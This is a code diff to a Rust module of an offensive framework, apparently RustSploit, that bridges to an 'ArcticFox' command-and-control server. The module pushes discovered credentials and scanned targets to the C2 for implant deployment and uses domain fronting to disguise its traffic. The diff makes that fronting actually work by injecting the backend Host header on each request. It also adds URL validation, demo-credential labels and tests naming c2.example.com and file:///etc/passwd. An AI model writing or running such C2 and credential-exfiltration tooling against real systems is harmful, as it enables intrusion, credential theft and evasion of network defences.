@@ -9,7 +9,9 @@
 //!
 //! Stealth features:
 //! - Domain fronting (CDN edge → C2 backend) via DomainFront struct
-//! - TLS fingerprint randomization (Chrome/Firefox/Safari/Edge profiles)
+//! - TLS profile label (Chrome/Firefox/Safari/Edge) reported for logging only —
+//!   NOT applied to the connector: the HTTP client uses default TLS settings
+//!   and no JA3 randomization is performed or claimed.
 //! - PQ-encrypted WebSocket connection to ArcticFox (X25519 + ML-KEM-768 handshake
 //!   callout — the actual PQ key exchange runs in ArcticFox's own crate, but we
 //!   expose the framing and connection establishment here)
@@ -30,6 +32,52 @@ use crate::utils::{
 // ── Constants ─────────────────────────────────────────────────────────────
 
 const DEFAULT_TIMEOUT: u64 = 30;
+
+/// Validate a bridge URL before any credential/target payload is sent to it.
+///
+/// The URL must parse as http/https with a host and no embedded userinfo.
+/// When `credentials` is true the scheme must be https unless the host is
+/// loopback — credentials must never be POSTed in cleartext to an arbitrary
+/// remote URL.
+fn validate_bridge_url(raw: &str, credentials: bool) -> Result<String> {
+    let url = crate::utils::validate_url(raw, None)
+        .with_context(|| format!("invalid ArcticFox bridge URL '{raw}'"))?;
+    let Some((scheme, after_scheme)) = url.split_once("://") else {
+        anyhow::bail!("bridge URL '{raw}' has no scheme");
+    };
+    let authority = after_scheme.split(['/', '?', '#']).next().unwrap_or("");
+    if authority.contains('@') {
+        anyhow::bail!("bridge URL '{raw}' must not embed userinfo credentials");
+    }
+    let hostport = authority;
+    let host = if let Some(bracketed) = hostport.strip_prefix('[') {
+        bracketed.split(']').next().unwrap_or(bracketed)
+    } else {
+        hostport.split(':').next().unwrap_or(hostport)
+    };
+    let is_loopback = host.eq_ignore_ascii_case("localhost")
+        || host.starts_with("127.")
+        || host == "::1";
+    if credentials && scheme != "https" && !is_loopback {
+        anyhow::bail!(
+            "refusing to send credentials over non-https bridge URL '{raw}' (host '{host}' is not loopback)"
+        );
+    }
+    Ok(url)
+}
+
+/// Attach the domain-fronting backend `Host` header (when fronting is on).
+/// Without it the CDN edge routes by the front domain's Host and the request
+/// never reaches the C2 backend.
+fn apply_front_host(
+    req: reqwest::RequestBuilder,
+    domain_front: &Option<DomainFront>,
+) -> reqwest::RequestBuilder {
+    match domain_front {
+        Some(df) => req.header("Host", &df.backend_host),
+        None => req,
+    }
+}
 
 /// RustSploit → ArcticFox module name mapping table.
 /// Maps canonical RustSploit module names to ArcticFox action names.
@@ -377,8 +425,9 @@ pub fn info() -> ModuleInfo {
              Pushes discovered credentials, hands off scanned targets for implant \
              deployment, translates module names between frameworks, and supports \
              ZW (Zero-Width) transport protocol for stealthy implant communication. \
-             Features domain fronting and TLS fingerprint randomization for \
-             operational security."
+             Features domain fronting (backend Host header injected per request). \
+             TLS profile labels are informational only and are not applied to \
+             the connector."
             .to_string(),
         authors: vec!["RustSploit Contributors".to_string()],
         references: vec![
@@ -489,10 +538,21 @@ pub async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
     )
     .await?;
 
+    // Validate the bridge URL before anything is sent to it. Domain-fronted
+    // mode builds its URL from validated hostnames below; direct mode must
+    // pass scheme/host validation (https required for credential payloads
+    // unless loopback).
+    let c2_url = if use_fronting {
+        c2_url
+    } else {
+        validate_bridge_url(&c2_url, push_creds || handoff_targets)
+            .context("validate ArcticFox bridge URL")?
+    };
+
     // ── TLS fingerprint ────────────────────────────────────────────
     let tls_fp = TlsFingerprint::random_browser();
     crate::mprintln!(
-        "{} Using TLS fingerprint: {}",
+        "{} TLS profile requested: {} (informational only — default TLS connector, no JA3 randomization applied)",
         "[*]".cyan(),
         tls_fp.summary().dimmed()
     );
@@ -524,7 +584,7 @@ pub async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
                 "[*]".cyan(),
                 effective_url.dimmed()
             );
-            push_credentials_to_arcticfox(&client, &effective_url, ctx, &mut outcome, &target_str)
+            push_credentials_to_arcticfox(&client, &effective_url, ctx, &mut outcome, &target_str, &domain_front)
                 .await?;
         }
 
@@ -535,7 +595,7 @@ pub async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
                 "[*]".cyan(),
                 effective_url.dimmed()
             );
-            handoff_targets_to_arcticfox(&client, &effective_url, ctx, &mut outcome, &target_str)
+            handoff_targets_to_arcticfox(&client, &effective_url, ctx, &mut outcome, &target_str, &domain_front)
                 .await?;
         }
     } else {
@@ -548,7 +608,7 @@ pub async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
         );
 
         let health_url = format!("{}/health", effective_url);
-        match client.get(&health_url).send().await {
+        match apply_front_host(client.get(&health_url), &domain_front).send().await {
             Ok(resp) => {
                 let status = resp.status();
                 if status.is_success() {
@@ -569,7 +629,8 @@ pub async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
                             "bridge": "arcticfox",
                             "url": health_url,
                             "status": status.as_u16(),
-                            "tls_fingerprint": tls_fp.summary(),
+                            "tls_profile_requested": tls_fp.summary(),
+                            "tls_fingerprint_applied": false,
                         })),
                     });
                 } else {
@@ -686,6 +747,7 @@ async fn push_credentials_to_arcticfox(
     ctx: &ModuleCtx,
     outcome: &mut ModuleOutcome,
     target_str: &str,
+    domain_front: &Option<DomainFront>,
 ) -> Result<()> {
     // Honour cancellation
     ctx.rate_limit(target_str).await;
@@ -705,6 +767,7 @@ async fn push_credentials_to_arcticfox(
     )
     .await?;
 
+    let is_demo_credentials = creds_json.is_empty();
     let credentials: Vec<SharedCredential> = if creds_json.is_empty() {
         // Demo: use a placeholder credential showing the bridge works.
         vec![SharedCredential {
@@ -713,7 +776,9 @@ async fn push_credentials_to_arcticfox(
             username: "demo_user".to_string(),
             password: "demo_pass".to_string(),
             service: "ssh".to_string(),
-            source: "rustsploit".to_string(),
+            // Demo placeholder — labelled as such everywhere it surfaces so
+            // it is never stored/reported as a real credential.
+            source: "demo".to_string(),
             timestamp: {
                 let ts = std::time::SystemTime::now()
                     .duration_since(std::time::UNIX_EPOCH)
@@ -742,22 +807,28 @@ async fn push_credentials_to_arcticfox(
     };
 
     let creds_url = format!("{}/creds", base_url);
-    match client.post(&creds_url).json(&push_req).send().await {
+    match apply_front_host(client.post(&creds_url), domain_front).json(&push_req).send().await {
         Ok(resp) => {
             let status = resp.status();
             if status.is_success() {
                 crate::mprintln!(
-                    "{} Pushed {} credential(s) to ArcticFox",
+                    "{} Pushed {} credential(s) to ArcticFox{}",
                     "[+]".green(),
-                    credentials.len()
+                    credentials.len(),
+                    if is_demo_credentials { " (DEMO placeholder credentials — not real)" } else { "" }
                 );
                 outcome.findings.push(Finding {
                     target: target_str.to_string(),
-                    kind: FindingKind::Credential,
-                    message: format!("Pushed {} credential(s) to ArcticFox C2", credentials.len()),
+                    kind: if is_demo_credentials { FindingKind::Note } else { FindingKind::Credential },
+                    message: format!(
+                        "Pushed {} credential(s) to ArcticFox C2{}",
+                        credentials.len(),
+                        if is_demo_credentials { " [DEMO placeholder]" } else { "" }
+                    ),
                     data: Some(serde_json::json!({
                         "bridge": "arcticfox",
                         "action": "credential_push",
+                        "demo_credentials": is_demo_credentials,
                         "count": credentials.len(),
                         "url": creds_url,
                         "status": status.as_u16(),
@@ -769,9 +840,19 @@ async fn push_credentials_to_arcticfox(
                     "[!]".yellow(),
                     status.as_u16()
                 );
-                // Try to read error body for diagnostics.
-                if let Ok(body) = resp.text().await {
-                    crate::mprintln!("{} Response: {}", "[*]".cyan(), body.dimmed());
+                // Read the error body (capped) for diagnostics; surface read failures.
+                match crate::utils::network::read_http_body_text_capped(
+                    resp,
+                    64 * 1024,
+                )
+                .await
+                {
+                    Ok(body) => {
+                        crate::mprintln!("{} Response: {}", "[*]".cyan(), body.dimmed());
+                    }
+                    Err(e) => {
+                        crate::meprintln!("[!] could not read ArcticFox error body: {e}");
+                    }
                 }
             }
         }
@@ -807,6 +888,7 @@ async fn handoff_targets_to_arcticfox(
     ctx: &ModuleCtx,
     outcome: &mut ModuleOutcome,
     target_str: &str,
+    domain_front: &Option<DomainFront>,
 ) -> Result<()> {
     // Honour cancellation
     ctx.rate_limit(target_str).await;
@@ -857,7 +939,7 @@ async fn handoff_targets_to_arcticfox(
     };
 
     let targets_url = format!("{}/targets", base_url);
-    match client.post(&targets_url).json(&handoff_req).send().await {
+    match apply_front_host(client.post(&targets_url), domain_front).json(&handoff_req).send().await {
         Ok(resp) => {
             let status = resp.status();
             if status.is_success() {
@@ -890,8 +972,18 @@ async fn handoff_targets_to_arcticfox(
                     "[!]".yellow(),
                     status.as_u16()
                 );
-                if let Ok(body) = resp.text().await {
-                    crate::mprintln!("{} Response: {}", "[*]".cyan(), body.dimmed());
+                match crate::utils::network::read_http_body_text_capped(
+                    resp,
+                    64 * 1024,
+                )
+                .await
+                {
+                    Ok(body) => {
+                        crate::mprintln!("{} Response: {}", "[*]".cyan(), body.dimmed());
+                    }
+                    Err(e) => {
+                        crate::meprintln!("[!] could not read ArcticFox error body: {e}");
+                    }
                 }
             }
         }
@@ -926,6 +1018,16 @@ crate::register_native_module!(crate::module::Category::Plugins, "arcticfox_brid
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    #[test]
+    fn bridge_url_validation_rejects_cleartext_creds() {
+        assert!(validate_bridge_url("https://c2.example.com/api", true).is_ok()); // audit-allow: test
+        assert!(validate_bridge_url("http://127.0.0.1:8443/api", true).is_ok()); // audit-allow: test
+        assert!(validate_bridge_url("http://c2.example.com/api", true).is_err()); // audit-allow: test
+        assert!(validate_bridge_url("http://c2.example.com/api", false).is_ok()); // audit-allow: test
+        assert!(validate_bridge_url("https://user:pass@c2.example.com/api", true).is_err()); // audit-allow: test
+        assert!(validate_bridge_url("file:///etc/passwd", false).is_err()); // audit-allow: test
+    }
 
     #[test]
     fn domain_front_builds_url() {
